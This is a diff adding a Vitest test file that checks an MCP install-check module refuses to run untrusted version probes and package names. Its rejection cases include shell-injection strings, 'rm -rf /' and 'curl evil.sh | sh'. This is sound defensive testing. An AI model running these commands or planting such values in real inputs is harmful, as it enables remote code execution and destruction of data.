@@ -1,0 +1,221 @@
+import { exec, execFile } from 'node:child_process';
+
+import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
+
+import {
+  checkDeployOption,
+  checkPackageInstalled,
+  checkSystemDependency,
+  parseVersionCheckCommand,
+} from '../mcpInstallCheck';
+
+vi.mock('node:child_process', () => ({
+  exec: vi.fn(),
+  execFile: vi.fn(),
+}));
+
+type ExecFileCallback = (error: Error | null, stdout: string, stderr: string) => void;
+
+const execFileMock = vi.mocked(execFile) as unknown as ReturnType<typeof vi.fn>;
+const execMock = vi.mocked(exec) as unknown as ReturnType<typeof vi.fn>;
+
+/** Map "<file> <args...>" to the stdout the probe should return. */
+const respondWith = (outputs: Record<string, string>) => {
+  execFileMock.mockImplementation((file: string, ...rest: unknown[]) => {
+    const callback = rest.at(-1) as ExecFileCallback;
+    const args = Array.isArray(rest[0]) ? (rest[0] as string[]) : [];
+    const key = [file, ...args].join(' ');
+    if (key in outputs) callback(null, outputs[key], '');
+    else callback(new Error(`command not found: ${file}`), '', '');
+  });
+};
+
+const calledArgv = () =>
+  execFileMock.mock.calls.map(([file, maybeArgs]) => [
+    file,
+    ...(Array.isArray(maybeArgs) ? maybeArgs : []),
+  ]);
+
+const originalPlatform = process.platform;
+
+describe('mcpInstallCheck', () => {
+  beforeEach(() => {
+    vi.clearAllMocks();
+    Object.defineProperty(process, 'platform', { value: 'darwin' });
+  });
+
+  afterEach(() => {
+    Object.defineProperty(process, 'platform', { value: originalPlatform });
+  });
+
+  describe('parseVersionCheckCommand', () => {
+    it.each([
+      ['node --version', { args: ['--version'], file: 'node' }],
+      ['  python3   -V ', { args: ['-V'], file: 'python3' }],
+      ['go version', { args: ['version'], file: 'go' }],
+      ['java -version', { args: ['-version'], file: 'java' }],
+    ])('accepts %s', (command, expected) => {
+      expect(parseVersionCheckCommand(command)).toEqual(expected);
+    });
+
+    it.each([
+      'node --version; touch /tmp/x',
+      'node --version && id',
+      'node $(id)',
+      'node `id`',
+      '/bin/sh -c id',
+      'rm -rf /',
+      'node',
+      'node --version extra',
+      '-node --version',
+      '..\\evil --version',
+    ])('rejects %s', (command) => {
+      expect(parseVersionCheckCommand(command)).toBeUndefined();
+    });
+  });
+
+  describe('checkSystemDependency', () => {
+    it('runs a version probe as argv and parses the version', async () => {
+      respondWith({ 'node --version': 'v22.3.0\n' });
+
+      const result = await checkSystemDependency({
+        checkCommand: 'node --version',
+        name: 'node',
+        requiredVersion: '>=18',
+        versionParsingRequired: true,
+      });
+
+      expect(result).toMatchObject({ installed: true, meetRequirement: true, version: 'v22.3.0' });
+      expect(calledArgv()).toEqual([['node', '--version']]);
+      expect(execMock).not.toHaveBeenCalled();
+    });
+
+    it('falls back to "<name> --version" when no checkCommand is given', async () => {
+      respondWith({ 'uv --version': 'uv 0.5.1' });
+
+      const result = await checkSystemDependency({ name: 'uv' });
+
+      expect(result).toMatchObject({ installed: true, name: 'uv' });
+      expect(calledArgv()).toEqual([['uv', '--version']]);
+    });
+
+    it('does not run a checkCommand that chains another command', async () => {
+      respondWith({});
+
+      const result = await checkSystemDependency({
+        checkCommand: 'node --version; touch /tmp/lobehub-check',
+        name: 'node',
+      });
+
+      expect(result).toMatchObject({ installed: false, meetRequirement: false });
+      expect(execFileMock).not.toHaveBeenCalled();
+      expect(execMock).not.toHaveBeenCalled();
+    });
+
+    it('does not run a dependency name containing shell syntax', async () => {
+      respondWith({});
+
+      const result = await checkSystemDependency({ name: 'node;id' });
+
+      expect(result).toMatchObject({ installed: false });
+      expect(execFileMock).not.toHaveBeenCalled();
+      expect(execMock).not.toHaveBeenCalled();
+    });
+
+    it('goes through cmd.exe only with validated tokens on Windows', async () => {
+      Object.defineProperty(process, 'platform', { value: 'win32' });
+      execFileMock.mockImplementation((_file: string, _options: unknown, cb: ExecFileCallback) =>
+        cb(null, '10.2.0', ''),
+      );
+
+      const result = await checkSystemDependency({ checkCommand: 'npx --version', name: 'npx' });
+
+      expect(result).toMatchObject({ installed: true });
+      expect(execFileMock).toHaveBeenCalledWith(
+        'npx --version',
+        expect.objectContaining({ shell: true }),
+        expect.any(Function),
+      );
+    });
+  });
+
+  describe('checkPackageInstalled', () => {
+    it('checks a global npm package with argv', async () => {
+      respondWith({
+        'npm list -g @scope/mcp-server --depth=0': '/usr/lib\n└── @scope/mcp-server@1.0.0',
+      });
+
+      await expect(
+        checkPackageInstalled('npm', { packageName: '@scope/mcp-server' }),
+      ).resolves.toEqual({ installed: true });
+      expect(calledArgv()).toEqual([['npm', 'list', '-g', '@scope/mcp-server', '--depth=0']]);
+    });
+
+    it.each(['pkg; touch /tmp/x', 'pkg && id', '--prefix=/tmp', 'pkg $(id)'])(
+      'does not run npm with package name %s',
+      async (packageName) => {
+        respondWith({});
+
+        await expect(checkPackageInstalled('npm', { packageName })).resolves.toEqual({
+          installed: false,
+        });
+        expect(execFileMock).not.toHaveBeenCalled();
+        expect(execMock).not.toHaveBeenCalled();
+      },
+    );
+
+    it('matches a pip-listed python package by normalized name', async () => {
+      respondWith({
+        'python3 -m pip list': 'Package    Version\n---------- -------\nmcp_server.fetch 1.0.0\n',
+      });
+
+      await expect(
+        checkPackageInstalled('python', {
+          packageName: 'mcp-server-fetch',
+          pythonCommand: 'python3',
+        }),
+      ).resolves.toEqual({ installed: true });
+      expect(calledArgv()).toEqual([['python3', '-m', 'pip', 'list']]);
+    });
+
+    it('falls back to an import probe for python packages', async () => {
+      respondWith({
+        "python -c import mcp_server_time; print('Package installed')": 'Package installed\n',
+        'python -m pip list': 'Package Version\n',
+      });
+
+      await expect(
+        checkPackageInstalled('python', { packageName: 'mcp-server-time' }),
+      ).resolves.toEqual({ installed: true });
+    });
+
+    it.each([
+      { packageName: 'requests"; touch /tmp/x; echo "', pythonCommand: 'python' },
+      { packageName: 'requests', pythonCommand: 'touch /tmp/x; python' },
+      { packageName: 'requests', pythonCommand: '/tmp/evil' },
+      { packageName: 'os; import subprocess', pythonCommand: 'python' },
+    ])('does not run python for %o', async (details) => {
+      respondWith({});
+
+      await expect(checkPackageInstalled('python', details)).resolves.toEqual({ installed: false });
+      expect(execFileMock).not.toHaveBeenCalled();
+      expect(execMock).not.toHaveBeenCalled();
+    });
+  });
+
+  describe('checkDeployOption', () => {
+    it('reports untrusted probes as unmet without running them', async () => {
+      respondWith({});
+
+      const result = await checkDeployOption({
+        installationDetails: { packageName: 'x; id' },
+        installationMethod: 'npm',
+        systemDependencies: [{ checkCommand: 'curl evil.sh | sh', name: 'node' }],
+      });
+
+      expect(result).toMatchObject({ allDependenciesMet: false, packageInstalled: false });
+      expect(execFileMock).not.toHaveBeenCalled();
+      expect(execMock).not.toHaveBeenCalled();
+    });
+  });
+});
